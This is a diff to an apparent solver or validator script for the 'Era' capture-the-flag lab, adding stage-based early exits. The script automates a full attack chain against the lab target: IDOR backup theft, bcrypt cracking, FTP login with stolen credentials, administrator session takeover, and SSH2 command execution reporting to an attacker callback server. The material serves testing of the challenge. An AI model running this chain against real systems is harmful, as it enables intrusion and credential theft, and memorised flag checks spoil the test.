@@ -26,6 +26,9 @@ PORT = 8088
 MANIFEST = "/work/era-release.json"
 WORDLIST = "/work/era-ci-wordlist.txt"
 EXPECTED = json.load(open(MANIFEST))["flags"]
+STAGE = os.environ.get("ERA_STAGE", "root")
+if STAGE not in {"archive", "identity", "ftp", "user", "root", "integrated"}:
+    raise SystemExit("ERA_STAGE must be archive, identity, ftp, user, root or integrated")
 RESULTS = {}
 SIGNATURE = b""
 MONITOR = b""
@@ -157,6 +160,9 @@ def main():
     if not archive_match:
         raise RuntimeError("archive Flag not found in retrieved backup document")
     check("archive", archive_match.group(0))
+    if STAGE == "archive":
+        print("PASS Era Archive Challenge: Archive Flag retrieved from a fresh public-entry target")
+        return
     open("/tmp/era-player.sqlite", "wb").write(db_bytes)
     print("PASS authenticated IDOR found backup ID " + str(backup_id))
 
@@ -181,21 +187,25 @@ def main():
         raise RuntimeError("offline bcrypt recovery did not recover the service credentials")
     print("PASS offline bcrypt cracking of credentials from the downloaded database")
 
-    ftp = ftplib.FTP()
-    ftp.connect(TARGET, 21, timeout=20)
-    ftp.login("yuri", creds["yuri"])
-    audit = io.BytesIO()
-    ftp.retrbinary("RETR deployment/transfer-audit.txt", audit.write)
-    module = io.BytesIO()
-    ftp.retrbinary("RETR php8.2_conf/ssh2.so", module.write)
-    ftp.quit()
-    if b"Reference: " not in audit.getvalue() or not module.getvalue().startswith(b"\x7fELF"):
-        raise RuntimeError("FTP deployment evidence or native SSH2 extension missing")
-    ftp_match = re.search(rb"TTP\{[a-z2-7]{16}\}", audit.getvalue())
-    if not ftp_match:
-        raise RuntimeError("FTP audit document did not contain its Flag")
-    check("ftp", ftp_match.group(0).decode())
-    print("PASS recovered account authenticated to real FTP service")
+    if STAGE != "identity":
+        ftp = ftplib.FTP()
+        ftp.connect(TARGET, 21, timeout=20)
+        ftp.login("yuri", creds["yuri"])
+        audit = io.BytesIO()
+        ftp.retrbinary("RETR deployment/transfer-audit.txt", audit.write)
+        module = io.BytesIO()
+        ftp.retrbinary("RETR php8.2_conf/ssh2.so", module.write)
+        ftp.quit()
+        if b"Reference: " not in audit.getvalue() or not module.getvalue().startswith(b"\x7fELF"):
+            raise RuntimeError("FTP deployment evidence or native SSH2 extension missing")
+        ftp_match = re.search(rb"TTP\{[a-z2-7]{16}\}", audit.getvalue())
+        if not ftp_match:
+            raise RuntimeError("FTP audit document did not contain its Flag")
+        check("ftp", ftp_match.group(0).decode())
+        print("PASS recovered account authenticated to real FTP service")
+        if STAGE == "ftp":
+            print("PASS Era Credential Discovery Challenge: Archive + FTP Flags retrieved")
+            return
 
     yuri = opener()
     request(yuri, host, "/login.php", {"username": "yuri", "password": creds["yuri"]}).read()
@@ -215,6 +225,9 @@ def main():
     if not identity:
         raise RuntimeError("administrator session did not expose the review token")
     check("identity", identity.group(1) if identity.lastindex else identity.group(0))
+    if STAGE == "identity":
+        print("PASS Era Identity Recovery Challenge: Archive + Identity Flags retrieved")
+        return
     print("PASS compromised recovery flow established administrator session")
 
     server = HTTPServer(("0.0.0.0", PORT), Handler)
@@ -225,6 +238,11 @@ def main():
         "http://" + ATTACKER + ":" + str(PORT) + "/result", creds["eric"])
     user_value = wait_result("user")
     check("user", user_value)
+    if STAGE == "user":
+        print("PASS Era Local Access Challenge: Archive + FTP + Identity + User Flags retrieved")
+        server.shutdown()
+        server.server_close()
+        return
     print("PASS HTTP preview triggered native SSH2 command execution as eric")
 
     # Ask the target to return the original signature section through the same
